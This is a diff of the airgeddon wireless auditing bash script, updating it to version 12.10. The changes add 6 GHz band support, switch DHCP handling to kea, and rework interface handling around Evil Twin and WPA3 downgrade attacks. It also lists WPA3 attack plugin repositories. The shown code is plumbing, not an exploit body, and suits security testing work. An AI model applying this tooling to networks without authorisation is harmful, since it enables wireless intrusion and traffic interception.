@@ -2,7 +2,7 @@
 #Title........: airgeddon.sh
 #Description..: This is a multi-use bash script for Linux systems to audit wireless networks.
 #Author.......: v1s1t0r
-#Version......: 11.60
+#Version......: 12.10
 #Usage........: bash airgeddon.sh
 #Bash Version.: 4.2 or later
 
@@ -52,7 +52,7 @@ optional_tools_names=(
 						"mdk4"
 						"hashcat"
 						"hostapd"
-						"dhcpd"
+						"kea-dhcp4"
 						"nft"
 						"ettercap"
 						"etterlog"
@@ -82,6 +82,21 @@ optional_tools_names=(
 
 update_tools=("curl")
 
+internal_tools=(
+				"xdpyinfo"
+				"xprop"
+				"ethtool"
+				"lsusb"
+				"rfkill"
+				"wget"
+				"ccze"
+				"xset"
+				"loginctl"
+				"arping"
+				"ss"
+				"play"
+			)
+
 declare -A possible_package_names=(
 									[${essential_tools_names[0]}]="iw" #iw
 									[${essential_tools_names[1]}]="awk / gawk" #awk
@@ -98,7 +113,7 @@ declare -A possible_package_names=(
 									[${optional_tools_names[3]}]="mdk4" #mdk4
 									[${optional_tools_names[4]}]="hashcat" #hashcat
 									[${optional_tools_names[5]}]="hostapd" #hostapd
-									[${optional_tools_names[6]}]="isc-dhcp-server / dhcp-server / dhcp" #dhcpd
+									[${optional_tools_names[6]}]="kea-dhcp4-server / kea" #kea-dhcp4
 									[${optional_tools_names[7]}]="nftables" #nft
 									[${optional_tools_names[8]}]="ettercap / ettercap-text-only / ettercap-graphical" #ettercap
 									[${optional_tools_names[9]}]="ettercap / ettercap-text-only / ettercap-graphical" #etterlog
@@ -133,8 +148,8 @@ declare -A possible_alias_names=(
 								)
 
 #General vars
-airgeddon_version="11.60"
-language_strings_expected_version="11.60-1"
+airgeddon_version="12.10"
+language_strings_expected_version="12.10-1"
 standardhandshake_filename="handshake-01.cap"
 standardpmkid_filename="pmkid_hash.txt"
 standardpmkidcap_filename="pmkid.cap"
@@ -143,6 +158,7 @@ timeout_capture_pmkid="45"
 timeout_capture_identities="45"
 timeout_certificates_analysis="45"
 timeout_wpa3_downgrade="25"
+timeout_wpa3_mfp_analysis="10"
 osversionfile_dir="/etc/"
 plugins_dir="plugins/"
 ag_orchestrator_file="ag.orchestrator.txt"
@@ -160,13 +176,17 @@ language_strings_file="language_strings.sh"
 broadcast_mac="FF:FF:FF:FF:FF:FF"
 minimum_hcxdumptool_filterap_version="6.0.0"
 minimum_hcxdumptool_bpf_version="6.3.0"
+minimum_hcxdumptool_frequencies_version="7.0.0"
 
-#5Ghz vars
+#5Ghz and 6Ghz vars
 ghz="Ghz"
 band_24ghz="2.4${ghz}"
 band_5ghz="5${ghz}"
+band_6ghz="6${ghz}"
 valid_channels_24_ghz_regexp="([1-9]|1[0-4])"
 valid_channels_24_and_5_ghz_regexp="([1-9]|1[0-4]|3[68]|4[02468]|5[02468]|6[024]|10[02468]|11[02468]|12[02468]|13[2468]|14[0249]|15[13579]|16[15])"
+valid_channels_6_ghz_regexp="(1|5|9|1[37]|2[15]|2[9]|3[37]|4[15]|4[9]|5[37]|6[15]|6[9]|7[37]|8[15]|8[9]|9[37]|10[15]|10[9]|11[37]|12[15]|12[9]|13[37]|14[15]|14[9]|15[37]|16[15]|16[9]|17[37]|18[15]|18[9]|19[37]|20[159]|21[37]|22[159]|233)"
+valid_channels_24_5_and_6_ghz_regexp="(${valid_channels_24_and_5_ghz_regexp}|${valid_channels_6_ghz_regexp})"
 minimum_wash_dualscan_version="1.6.5"
 
 #aircrack vars
@@ -208,10 +228,8 @@ wep_besside_log="ag.besside.log"
 
 #WPA3 vars
 aircrack_wpa3_version="1.7"
-plugin_x="under_construction_message"
-plugin_x_under_construction="under_construction"
-plugin_y="under_construction_message"
-plugin_y_under_construction="under_construction"
+wpa3_plugin_menu_option_functions=()
+wpa3_plugin_menu_option_language_strings=()
 
 #Docker vars
 docker_based_distro="Kali"
@@ -249,14 +267,22 @@ mail="v1s1t0r.1s.h3r3@gmail.com"
 author="v1s1t0r"
 wpa3_online_attack_plugin_repo="https://${repository_hostname}/OscarAkaElvis/airgeddon-plugins"
 wpa3_dragon_drain_plugin_repo="https://${repository_hostname}/Janek79ax/dragon-drain-wpa3-airgeddon-plugin"
+wpa3_cookie_guzzler_plugin_repo="https://${repository_hostname}/OscarAkaElvis/airgeddon-plugins"
 
-#Dhcpd, Hostapd, Hostapd-wpe, Hostapd-mana and misc Evil Twin vars
+#Dhcp server, Hostapd, Hostapd-wpe, Hostapd-mana and misc Evil Twin vars
 loopback_ip="127.0.0.1"
 loopback_ipv6="::1/128"
 loopback_interface="lo"
 routing_tmp_file="ag.iptables_nftables"
-dhcpd_file="ag.dhcpd.conf"
-dhcpd_pid_file="dhcpd.pid"
+dhcp_config_file=""
+kea_file_prefix=""
+kea_leases_file=""
+kea_runtime_dir="/var/lib/kea/"
+kea_runtime_lock_dir="${system_tmpdir}ag.kea_runtime_lock"
+kea_runtime_original_owner=""
+kea_runtime_ownership_changed=0
+kea_pid_file=""
+kea_placeholder_pid=""
 dnsmasq_file="ag.dnsmasq.conf"
 internet_dns1="8.8.8.8"
 internet_dns2="8.8.4.4"
@@ -326,14 +352,11 @@ secondary_bssid=""
 secondary_essid=""
 secondary_channel=""
 secondary_enc=""
+secondary_target_band_id=""
 asleap_pot_tmp="ag.asleap_tmp.txt"
 channelfile="ag.et_channel.txt"
+bandfile="ag.et_band.txt"
 customportals_php_as_cgi=1
-possible_dhcp_leases_files=(
-								"/var/lib/dhcp/dhcpd.leases"
-								"/var/state/dhcp/dhcpd.leases"
-								"/var/lib/dhcpd/dhcpd.leases"
-							)
 possible_beef_known_locations=(
 									"/usr/share/beef/"
 									"/usr/share/beef-xss/"
@@ -386,36 +409,41 @@ known_arm_compatible_distros=(
 							)
 
 #Sponsors
-sponsors=(
+current_sponsors=(
+		"Matthew Ebert"
+		"SkipTooLow"
+		)
+
+past_sponsors=(
 		"Raleigh2016"
 		"hmmlopl"
 		"codythebeast89"
 		"Kaliscandinavia"
 		"Furrycoder"
 		"Jonathon Coy"
-		"Matthew Ebert"
+		"weedhed4lf"
 		)
 
 #Hint vars
-declare main_hints=(128 134 163 437 438 442 445 516 590 626 660 697 699 712 739)
+declare main_hints=(128 134 163 437 438 442 445 516 590 626 660 697 699 712 739 227)
 declare dos_hints=(129 131 133 697 699)
-declare handshake_pmkid_decloaking_hints=(127 130 132 664 665 697 699 728 729)
+declare handshake_pmkid_decloaking_hints=(127 130 132 664 665 697 699 728 729 227)
 declare dos_handshake_decloak_hints=(142 697 699 733 739)
 declare dos_info_gathering_enterprise_hints=(697 699 733 739)
-declare decrypt_hints=(171 179 208 244 163 697 699)
-declare personal_decrypt_hints=(171 178 179 208 244 163 697 699)
-declare enterprise_decrypt_hints=(171 179 208 244 163 610 697 699)
-declare select_interface_hints=(246 697 699 712 739)
+declare decrypt_hints=(171 179 208 244 163 697 699 227)
+declare personal_decrypt_hints=(171 178 179 208 244 163 697 699 227)
+declare enterprise_decrypt_hints=(171 179 208 244 163 610 697 699 227)
+declare select_interface_hints=(246 697 699 712 739 227)
 declare language_hints=(250 438)
-declare option_hints=(445 250 448 477 591 626 697 699)
-declare evil_twin_hints=(254 258 264 269 309 328 400 509 697 699 739)
+declare option_hints=(445 250 448 477 591 626 697 699 227)
+declare evil_twin_hints=(254 258 264 269 309 328 400 509 697 699 739 227)
 declare evil_twin_dos_hints=(267 268 509 697 699)
-declare wpa3_dos_hints=(267 268 697 699 777)
+declare wpa3_dos_hints=(267 268 697 699 777 227)
 declare beef_hints=(408)
-declare wps_hints=(342 343 344 356 369 390 490 625 697 699 739)
-declare wep_hints=(431 429 428 432 433 697 699 739)
-declare enterprise_hints=(112 332 483 518 629 301 697 699 739 742)
-declare wpa3_hints=(128 134 437 438 442 445 516 590 626 660 697 699 764)
+declare wps_hints=(342 343 344 356 369 390 490 625 697 699 739 227)
+declare wep_hints=(431 429 428 432 433 697 699 739 227)
+declare enterprise_hints=(112 332 483 518 629 301 697 699 739 742 227)
+declare wpa3_hints=(128 134 437 438 442 445 516 590 626 660 697 699 764 227 843)
 
 #Charset vars
 crunch_lowercasecharset="abcdefghijklmnopqrstuvwxyz"
@@ -694,6 +722,15 @@ function option_toggle() {
 			secondary_phy_interface=$(physical_interface_finder "${secondary_wifi_interface}")
 			check_interface_supported_bands "${secondary_phy_interface}" "secondary_wifi_interface"
 		;;
+		"AIRGEDDON_6GHZ_ENABLED")
+			phy_interface=$(physical_interface_finder "${interface}")
+			check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
+			secondary_phy_interface=$(physical_interface_finder "${secondary_wifi_interface}")
+			check_interface_supported_bands "${secondary_phy_interface}" "secondary_wifi_interface"
+		;;
+		"AIRGEDDON_EVIL_TWIN_SOUNDS")
+			initialize_sounds
+		;;
 	esac
 
 	return 0
@@ -762,6 +799,7 @@ function debug_print() {
 							"read_yesno"
 							"register_instance_pid"
 							"remove_warnings"
+							"resolve_interface_name"
 							"set_absolute_path"
 							"set_script_paths"
 							"special_text_missed_optional_tool"
@@ -937,7 +975,7 @@ function check_monitor_enabled() {
 	return 0
 }
 
-#Check if an interface is a wifi adapter or not
+#Check if an interface is a Wi-Fi adapter or not
 function check_interface_wifi() {
 
 	debug_print
@@ -946,13 +984,13 @@ function check_interface_wifi() {
 	return $?
 }
 
-#Create a list of interfaces associated to its macs
+#Create a list of interfaces associated to their MAC addresses
 function renew_ifaces_and_macs_list() {
 
 	debug_print
 
-	readarray -t IFACES_AND_MACS < <(ip link | grep -E "^[0-9]+" | cut -d ':' -f 2 | awk '{print $1}' | grep -E "^lo$" -v | grep "${interface}" -v)
-	declare -gA ifaces_and_macs
+	readarray -t IFACES_AND_MACS < <(ip link | grep -E "^[0-9]+" | cut -d ':' -f 2 | awk '{print $1}' | grep -E "^lo$" -v)
+	declare -gA ifaces_and_macs=()
 	for iface_name in "${IFACES_AND_MACS[@]}"; do
 		if [ -f "/sys/class/net/${iface_name}/address" ]; then
 			mac_item=$(cat "/sys/class/net/${iface_name}/address" 2> /dev/null)
@@ -962,13 +1000,13 @@ function renew_ifaces_and_macs_list() {
 		fi
 	done
 
-	declare -gA ifaces_and_macs_switched
+	declare -gA ifaces_and_macs_switched=()
 	for iface_name in "${!ifaces_and_macs[@]}"; do
 		ifaces_and_macs_switched[${ifaces_and_macs[${iface_name}]}]=${iface_name}
 	done
 }
 
-#Check the interface coherence between interface names and macs
+#Check the interface coherence between interface names and MAC addresses
 function check_interface_coherence() {
 
 	debug_print
@@ -1002,6 +1040,84 @@ function check_interface_coherence() {
 	fi
 
 	return ${interface_auto_change}
+}
+
+#Resolve an interface name after a mode change
+function resolve_interface_name() {
+
+	debug_print
+
+	local original_interface="${1}"
+	local parsed_interface="${2}"
+	local expected_mode="${3,,}"
+	local original_phy="${4}"
+	local interface_mac="${5}"
+	local coherent_interface
+	local candidate_interface
+	local candidate_info
+	local candidate_mode
+	local candidate_phy
+	local candidate_mac
+	local candidate_interfaces
+	local phy_candidates=()
+	local mac_candidates=()
+
+	[[ "${original_phy}" =~ ^phy[[:digit:]]+$ ]] || original_phy=""
+
+	if [ "${original_interface}" = "${interface}" ] && declare -F check_interface_coherence > /dev/null; then
+		coherent_interface=$(check_interface_coherence > /dev/null; printf '%s' "${interface}")
+	fi
+
+	for candidate_interface in "${coherent_interface}" "${parsed_interface}" "${original_interface}"; do
+		if [ -z "${candidate_interface}" ]; then
+			continue
+		fi
+		if ! candidate_info=$(iw "${candidate_interface}" info 2> /dev/null); then
+			continue
+		fi
+		candidate_mode=$(awk '$1 == "type" {print $2; exit}' <<< "${candidate_info}")
+		if [ "${candidate_mode}" != "${expected_mode}" ]; then
+			continue
+		fi
+		candidate_phy=$(basename "$(readlink "/sys/class/net/${candidate_interface}/phy80211")" 2> /dev/null)
+		if [ -n "${original_phy}" ] && [ "${candidate_phy}" != "${original_phy}" ]; then
+			continue
+		fi
+		printf '%s' "${candidate_interface}"
+		return 0
+	done
+
+	readarray -t candidate_interfaces < <(iw dev 2> /dev/null | awk '$1 == "Interface" {print $2}')
+	for candidate_interface in "${candidate_interfaces[@]}"; do
+		candidate_phy=$(basename "$(readlink "/sys/class/net/${candidate_interface}/phy80211")" 2> /dev/null)
+		if [ -n "${original_phy}" ] && [ "${candidate_phy}" != "${original_phy}" ]; then
+			continue
+		fi
+		if ! candidate_info=$(iw "${candidate_interface}" info 2> /dev/null); then
+			continue
+		fi
+		candidate_mode=$(awk '$1 == "type" {print $2; exit}' <<< "${candidate_info}")
+		if [ "${candidate_mode}" != "${expected_mode}" ]; then
+			continue
+		fi
+		if [ -n "${original_phy}" ]; then
+			phy_candidates+=("${candidate_interface}")
+		fi
+		candidate_mac=$(cat "/sys/class/net/${candidate_interface}/address" 2> /dev/null)
+		if [ -n "${interface_mac}" ] && [ "${candidate_mac}" = "${interface_mac}" ]; then
+			mac_candidates+=("${candidate_interface}")
+		fi
+	done
+
+	if [ "${#mac_candidates[@]}" -eq 1 ]; then
+		printf '%s' "${mac_candidates[0]}"
+		return 0
+	fi
+	if [ "${#phy_candidates[@]}" -eq 1 ]; then
+		printf '%s' "${phy_candidates[0]}"
+		return 0
+	fi
+	return 1
 }
 
 #Check if an adapter is compatible to airmon
@@ -1054,7 +1170,7 @@ function set_wps_mac_parameters() {
 	four_wpsbssid_last_digits_clean=${four_wpsbssid_last_digits//:}
 }
 
-#Check if wash has json option
+#Check if wash has JSON option
 function check_json_option_on_wash() {
 
 	debug_print
@@ -1084,14 +1200,15 @@ function wash_json_scan() {
 
 	wash_band_modifier=""
 	if [ "${wps_channel}" -gt 14 ]; then
-		if [ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
-			echo
-			language_strings "${language}" 515 "red"
-			language_strings "${language}" 115 "read"
-			return 1
-		else
-			wash_band_modifier="-5"
+		if [ -z "${wps_target_band_id}" ]; then
+			wps_target_band_id="${band_5ghz}"
 		fi
+
+		if ! check_target_band_supported_by_interface "main_wifi_interface" "wps"; then
+			return 1
+		fi
+
+		wash_band_modifier="-5"
 	fi
 
 	timeout -s SIGTERM 240 wash -i "${interface}" --scan -n 100 -j "${wash_band_modifier}" 2> /dev/null > "${tmpdir}wps_fifo" &
@@ -1326,7 +1443,7 @@ function integrate_algorithms_pins() {
 	return 1
 }
 
-#Search for target wps bssid mac in pin database and set the vars to be used
+#Search for target wps bssid MAC address in pin database and set the vars to be used
 #shellcheck disable=SC2128
 function search_in_pin_database() {
 
@@ -1478,7 +1595,7 @@ function check_vif_support() {
 	fi
 }
 
-#Returns warning messages if long wifi names detected
+#Returns warning messages if long Wi-Fi names detected
 function check_interface_wifi_longname() {
 
 	debug_print
@@ -1514,7 +1631,7 @@ function check_supported_standards() {
 
 	debug_print
 
-	if iw phy "${1}" info | grep -Eq 'HT20/HT40' 2> /dev/null; then
+	if iw phy "${1}" info | grep -Eq 'HT20' 2> /dev/null; then
 		standard_80211n=1
 	else
 		standard_80211n=0
@@ -1532,11 +1649,56 @@ function check_supported_standards() {
 		standard_80211ax=0
 	fi
 
-	if iw phy "${1}" info | grep -Eq 'EHT bw=20 MHz' 2> /dev/null; then
+	if iw phy "${1}" info | grep -Eq 'EHT PHY Capabilities.*0x0*[1-9A-Fa-f]' 2> /dev/null; then
 		standard_80211be=1
 	else
 		standard_80211be=0
 	fi
+
+	if [ "${standard_80211be}" -eq 1 ]; then
+		wifi_standard_short="(WiFi7)"
+	elif [ "${standard_80211ax}" -eq 1 ]; then
+		if iw phy "${1}" channels 2> /dev/null | grep -Ei "5955(\.0)? MHz" > /dev/null; then
+			wifi_standard_short="(WiFi6e)"
+		else
+			wifi_standard_short="(WiFi6)"
+		fi
+	elif [ "${standard_80211ac}" -eq 1 ]; then
+		wifi_standard_short="(WiFi5)"
+	elif [ "${standard_80211n}" -eq 1 ]; then
+		wifi_standard_short="(WiFi4)"
+	else
+		wifi_standard_short=""
+	fi
+}
+
+#Build channel to frequency mappings for different bands
+function channel_mappings() {
+
+	debug_print
+
+	declare -gA channels_to_freq_correspondence
+	declare -ga channels_24ghz_list
+	declare -ga channels_5ghz_list
+	declare -ga channels_6ghz_list
+
+	channels_24ghz_list=(1 2 3 4 5 6 7 8 9 10 11 12 13 14)
+	channels_5ghz_list=(36 40 44 48 52 56 60 64 100 104 108 112 116 120 124 128 132 136 140 144 149 153 157 161 165)
+	channels_6ghz_list=()
+
+	for ch in "${channels_24ghz_list[@]}"; do
+		channels_to_freq_correspondence["2.4Ghz,${ch}"]=$((2407 + (5 * ch)))
+	done
+	channels_to_freq_correspondence["2.4Ghz,14"]="2484"
+
+	for ch in "${channels_5ghz_list[@]}"; do
+		channels_to_freq_correspondence["5Ghz,${ch}"]=$((5000 + (5 * ch)))
+	done
+
+	for ((ch=1; ch<=233; ch+=4)); do
+		channels_6ghz_list+=("${ch}")
+		channels_to_freq_correspondence["6Ghz,${ch}"]=$((5955 + (5 * (ch - 1))))
+	done
 }
 
 #Check the bands supported by a given physical adapter
@@ -1559,6 +1721,21 @@ function check_interface_supported_bands() {
 			interfaces_band_info["${2},text"]="${band_24ghz}, ${band_5ghz} (${red_color}${disabled_text[${language}]}${pink_color})"
 		;;
 	esac
+
+	get_6ghz_band_info_from_phy_interface "${1}"
+	case "$?" in
+		"0")
+			interfaces_band_info["${2},6Ghz_allowed"]=1
+			interfaces_band_info["${2},text"]="${interfaces_band_info[${2},text]}, ${band_6ghz}"
+		;;
+		"1")
+			interfaces_band_info["${2},6Ghz_allowed"]=0
+		;;
+		"2")
+			interfaces_band_info["${2},6Ghz_allowed"]=0
+			interfaces_band_info["${2},text"]="${interfaces_band_info[${2},text]}, ${band_6ghz} (${red_color}${disabled_text[${language}]}${pink_color})"
+		;;
+	esac
 }
 
 #Check 5Ghz band info from a given physical interface
@@ -1568,6 +1745,25 @@ function get_5ghz_band_info_from_phy_interface() {
 
 	if iw phy "${1}" channels 2> /dev/null | grep -Ei "5180(\.0)? MHz" > /dev/null; then
 		if "${AIRGEDDON_5GHZ_ENABLED:-true}"; then
+			return 0
+		else
+			return 2
+		fi
+	fi
+
+	return 1
+}
+
+#Check 6Ghz band info from a given physical interface
+function get_6ghz_band_info_from_phy_interface() {
+
+	debug_print
+
+	if iw phy "${1}" channels 2> /dev/null | grep -Ei "5955(\.0)? MHz" > /dev/null; then
+		if ! "${AIRGEDDON_5GHZ_ENABLED:-false}"; then
+			return 2
+		fi
+		if "${AIRGEDDON_6GHZ_ENABLED:-true}"; then
 			return 0
 		else
 			return 2
@@ -1622,6 +1818,11 @@ function prepare_et_interface() {
 	debug_print
 	local original_et_interface="${interface}"
 
+	local original_interface="${interface}"
+	local original_phy="${phy_interface}"
+	local original_mac
+	original_mac=$(cat "/sys/class/net/${interface}/address" 2> /dev/null)
+
 	et_initial_state=${ifacemode}
 
 	if [ "${ifacemode}" != "Managed" ]; then
@@ -1629,16 +1830,33 @@ function prepare_et_interface() {
 		if [ "${interface_airmon_compatible}" -eq 1 ]; then
 
 			new_interface=$(${airmon} stop "${interface}" 2> /dev/null | grep station | head -n 1)
-			ifacemode="Managed"
 			[[ ${new_interface} =~ \]?([A-Za-z0-9]+)\)?$ ]] && new_interface="${BASH_REMATCH[1]}"
 
-			if [ "${interface}" != "${new_interface}" ]; then
-				if check_interface_coherence; then
-					interface=${new_interface}
-					phy_interface=$(physical_interface_finder "${interface}")
-					check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
-					current_iface_on_messages="${interface}"
+			if ! new_interface=$(resolve_interface_name "${original_interface}" "${new_interface}" "managed" "${original_phy}" "${original_mac}"); then
+				if ! ip link show dev "${original_interface}" > /dev/null 2>&1; then
+					interface=""
+					phy_interface=""
+					interface_mac=""
+					ifacemode=""
+					register_selected_interface "main" "" ""
 				fi
+				echo
+				language_strings "${language}" 855 "red"
+				language_strings "${language}" 115 "read"
+				if [ -z "${interface}" ]; then
+					select_interface
+				fi
+				return 1
+			fi
+			ifacemode="Managed"
+
+			if [ "${original_interface}" != "${new_interface}" ]; then
+				interface="${new_interface}"
+				phy_interface=$(physical_interface_finder "${interface}")
+				check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
+				interface_mac=$(cat "/sys/class/net/${interface}/address" 2> /dev/null)
+				current_iface_on_messages="${interface}"
+				register_selected_interface "main" "${interface}" "${phy_interface}"
 				echo
 				language_strings "${language}" 15 "yellow"
 			fi
@@ -1662,12 +1880,20 @@ function prepare_et_interface() {
 			deauther_secondary_interface="${interface}"
 		fi
 	fi
+
+	return 0
 }
 
 #Restore the state of the interfaces after Evil Twin or Enterprise attack process
 function restore_et_interface() {
 
 	debug_print
+
+	local original_interface="${interface}"
+	local original_phy="${phy_interface}"
+	local original_mac
+	local restore_failed=0
+	original_mac=$(cat "/sys/class/net/${interface}/address" 2> /dev/null)
 
 	echo
 	language_strings "${language}" 299 "blue"
@@ -1693,17 +1919,31 @@ function restore_et_interface() {
 				echo
 				language_strings "${language}" 435 "red"
 				language_strings "${language}" 115 "read"
-				return
+				control_routing_status "end"
+				return 1
 			fi
 
-			ifacemode="Monitor"
-
 			[[ ${new_interface} =~ \]?([A-Za-z0-9]+)\)?$ ]] && new_interface="${BASH_REMATCH[1]}"
-			if [ "${interface}" != "${new_interface}" ]; then
-				interface=${new_interface}
+			if new_interface=$(resolve_interface_name "${original_interface}" "${new_interface}" "monitor" "${original_phy}" "${original_mac}"); then
+				interface="${new_interface}"
 				phy_interface=$(physical_interface_finder "${interface}")
 				check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
+				interface_mac=$(cat "/sys/class/net/${interface}/address" 2> /dev/null)
+				ifacemode="Monitor"
 				current_iface_on_messages="${interface}"
+				register_selected_interface "main" "${interface}" "${phy_interface}"
+			else
+				restore_failed=1
+				if ! ip link show dev "${original_interface}" > /dev/null 2>&1; then
+					interface=""
+					phy_interface=""
+					interface_mac=""
+					ifacemode=""
+					register_selected_interface "main" "" ""
+				fi
+				echo
+				language_strings "${language}" 854 "red"
+				language_strings "${language}" 115 "read"
 			fi
 		else
 			if set_mode_without_airmon "${interface}" "monitor"; then
@@ -1713,12 +1953,23 @@ function restore_et_interface() {
 	fi
 
 	control_routing_status "end"
+
+	if [ -z "${interface}" ]; then
+		select_interface
+	fi
+
+	return ${restore_failed}
 }
 
 #Assure the mode of the interface before the WPA3 downgrade attack process
 function prepare_wpa3_downgrade_interface() {
 
 	debug_print
+
+	local original_interface="${interface}"
+	local original_phy="${phy_interface}"
+	local original_mac
+	original_mac=$(cat "/sys/class/net/${interface}/address" 2> /dev/null)
 
 	downgrade_initial_state=${ifacemode}
 
@@ -1727,16 +1978,34 @@ function prepare_wpa3_downgrade_interface() {
 		if [ "${interface_airmon_compatible}" -eq 1 ]; then
 
 			new_interface=$(${airmon} stop "${interface}" 2> /dev/null | grep station | head -n 1)
-			ifacemode="Managed"
 			[[ ${new_interface} =~ \]?([A-Za-z0-9]+)\)?$ ]] && new_interface="${BASH_REMATCH[1]}"
 
-			if [ "${interface}" != "${new_interface}" ]; then
-				if check_interface_coherence; then
-					interface=${new_interface}
-					phy_interface=$(physical_interface_finder "${interface}")
-					check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
-					current_iface_on_messages="${interface}"
+			if ! new_interface=$(resolve_interface_name "${original_interface}" "${new_interface}" "managed" "${original_phy}" "${original_mac}"); then
+				if ! ip link show dev "${original_interface}" > /dev/null 2>&1; then
+					interface=""
+					phy_interface=""
+					interface_mac=""
+					ifacemode=""
+					register_selected_interface "main" "" ""
 				fi
+				echo
+				language_strings "${language}" 855 "red"
+				language_strings "${language}" 115 "read"
+				if [ -z "${interface}" ]; then
+					select_interface
+				fi
+				return 1
+			fi
+
+			ifacemode="Managed"
+
+			if [ "${original_interface}" != "${new_interface}" ]; then
+				interface="${new_interface}"
+				phy_interface=$(physical_interface_finder "${interface}")
+				check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
+				interface_mac=$(cat "/sys/class/net/${interface}/address" 2> /dev/null)
+				current_iface_on_messages="${interface}"
+				register_selected_interface "main" "${interface}" "${phy_interface}"
 				echo
 				language_strings "${language}" 15 "yellow"
 			fi
@@ -1751,12 +2020,19 @@ function prepare_wpa3_downgrade_interface() {
 			fi
 		fi
 	fi
+
+	return 0
 }
 
 #Restore the state of the interfaces after WAP3 downgrade attack process
 function restore_wpa3_downgrade_interface() {
 
 	debug_print
+
+	local original_interface="${interface}"
+	local original_phy="${phy_interface}"
+	local original_mac
+	original_mac=$(cat "/sys/class/net/${interface}/address" 2> /dev/null)
 
 	echo
 	language_strings "${language}" 299 "blue"
@@ -1779,17 +2055,33 @@ function restore_wpa3_downgrade_interface() {
 				echo
 				language_strings "${language}" 435 "red"
 				language_strings "${language}" 115 "read"
-				return
+				return 1
 			fi
 
-			ifacemode="Monitor"
-
 			[[ ${new_interface} =~ \]?([A-Za-z0-9]+)\)?$ ]] && new_interface="${BASH_REMATCH[1]}"
-			if [ "${interface}" != "${new_interface}" ]; then
-				interface=${new_interface}
+			if new_interface=$(resolve_interface_name "${original_interface}" "${new_interface}" "monitor" "${original_phy}" "${original_mac}"); then
+				interface="${new_interface}"
 				phy_interface=$(physical_interface_finder "${interface}")
 				check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
+				interface_mac=$(cat "/sys/class/net/${interface}/address" 2> /dev/null)
+				ifacemode="Monitor"
 				current_iface_on_messages="${interface}"
+				register_selected_interface "main" "${interface}" "${phy_interface}"
+			else
+				if ! ip link show dev "${original_interface}" > /dev/null 2>&1; then
+					interface=""
+					phy_interface=""
+					interface_mac=""
+					ifacemode=""
+					register_selected_interface "main" "" ""
+				fi
+				echo
+				language_strings "${language}" 854 "red"
+				language_strings "${language}" 115 "read"
+				if [ -z "${interface}" ]; then
+					select_interface
+				fi
+				return 1
 			fi
 		else
 			if set_mode_without_airmon "${interface}" "monitor"; then
@@ -1814,9 +2106,15 @@ function managed_option() {
 
 	debug_print
 
+	local original_phy
+	local original_mac
+
 	if ! check_to_set_managed "${1}"; then
 		return 1
 	fi
+
+	original_phy=$(physical_interface_finder "${1}")
+	original_mac=$(cat "/sys/class/net/${1}/address" 2> /dev/null)
 
 	disable_rfkill
 
@@ -1835,18 +2133,34 @@ function managed_option() {
 			fi
 		else
 			new_interface=$(${airmon} stop "${1}" 2> /dev/null | grep station | head -n 1)
-			ifacemode="Managed"
 			[[ ${new_interface} =~ \]?([A-Za-z0-9]+)\)?$ ]] && new_interface="${BASH_REMATCH[1]}"
 
-			if [ "${interface}" != "${new_interface}" ]; then
-				if check_interface_coherence; then
-					interface=${new_interface}
-					phy_interface=$(physical_interface_finder "${interface}")
-					check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
-				else
-					interface="${new_interface}"
+			if ! new_interface=$(resolve_interface_name "${1}" "${new_interface}" "managed" "${original_phy}" "${original_mac}"); then
+				if ! ip link show dev "${1}" > /dev/null 2>&1; then
+					interface=""
+					phy_interface=""
+					interface_mac=""
+					ifacemode=""
+					register_selected_interface "main" "" ""
 				fi
+				current_iface_on_messages="${1}"
+				echo
+				language_strings "${language}" 855 "red"
+				language_strings "${language}" 115 "read"
+				if [ -z "${interface}" ]; then
+					select_interface
+				fi
+				return 1
+			fi
+			ifacemode="Managed"
+
+			if [ "${interface}" != "${new_interface}" ]; then
+				interface="${new_interface}"
+				phy_interface=$(physical_interface_finder "${interface}")
+				check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
+				interface_mac=$(cat "/sys/class/net/${interface}/address" 2> /dev/null)
 				current_iface_on_messages="${interface}"
+				register_selected_interface "main" "${interface}" "${phy_interface}"
 				echo
 				language_strings "${language}" 15 "yellow"
 			fi
@@ -1863,9 +2177,24 @@ function managed_option() {
 			new_secondary_interface=$(${airmon} stop "${1}" 2> /dev/null | grep station | head -n 1)
 			[[ ${new_secondary_interface} =~ \]?([A-Za-z0-9]+)\)?$ ]] && new_secondary_interface="${BASH_REMATCH[1]}"
 
+			if ! new_secondary_interface=$(resolve_interface_name "${1}" "${new_secondary_interface}" "managed" "${original_phy}" "${original_mac}"); then
+				if ! ip link show dev "${1}" > /dev/null 2>&1; then
+					secondary_wifi_interface=""
+					secondary_phy_interface=""
+					register_selected_interface "secondary" "" ""
+				fi
+				current_iface_on_messages="${1}"
+				echo
+				language_strings "${language}" 855 "red"
+				language_strings "${language}" 115 "read"
+				return 1
+			fi
+
 			if [ "${1}" != "${new_secondary_interface}" ]; then
 				secondary_wifi_interface=${new_secondary_interface}
+				secondary_phy_interface=$(physical_interface_finder "${secondary_wifi_interface}")
 				current_iface_on_messages="${secondary_wifi_interface}"
+				register_selected_interface "secondary" "${secondary_wifi_interface}" "${secondary_phy_interface}"
 				echo
 				language_strings "${language}" 15 "yellow"
 			fi
@@ -1883,9 +2212,15 @@ function monitor_option() {
 
 	debug_print
 
+	local original_phy
+	local original_mac
+
 	if ! check_to_set_monitor "${1}"; then
 		return 1
 	fi
+
+	original_phy=$(physical_interface_finder "${1}")
+	original_mac=$(cat "/sys/class/net/${1}/address" 2> /dev/null)
 
 	disable_rfkill
 
@@ -1904,11 +2239,7 @@ function monitor_option() {
 				ifacemode="Monitor"
 			fi
 		else
-			if [ "${check_kill_needed}" -eq 1 ]; then
-				language_strings "${language}" 19 "blue"
-				${airmon} check kill > /dev/null 2>&1
-				nm_processes_killed=1
-			fi
+			run_airmon_check_kill "legacy" "show_message"
 
 			desired_interface_name=""
 			new_interface=$(${airmon} start "${1}" 2> /dev/null | grep monitor)
@@ -1921,18 +2252,34 @@ function monitor_option() {
 				return 1
 			fi
 
-			ifacemode="Monitor"
 			[[ ${new_interface} =~ \]?([A-Za-z0-9]+)\)?$ ]] && new_interface="${BASH_REMATCH[1]}"
 
-			if [ "${interface}" != "${new_interface}" ]; then
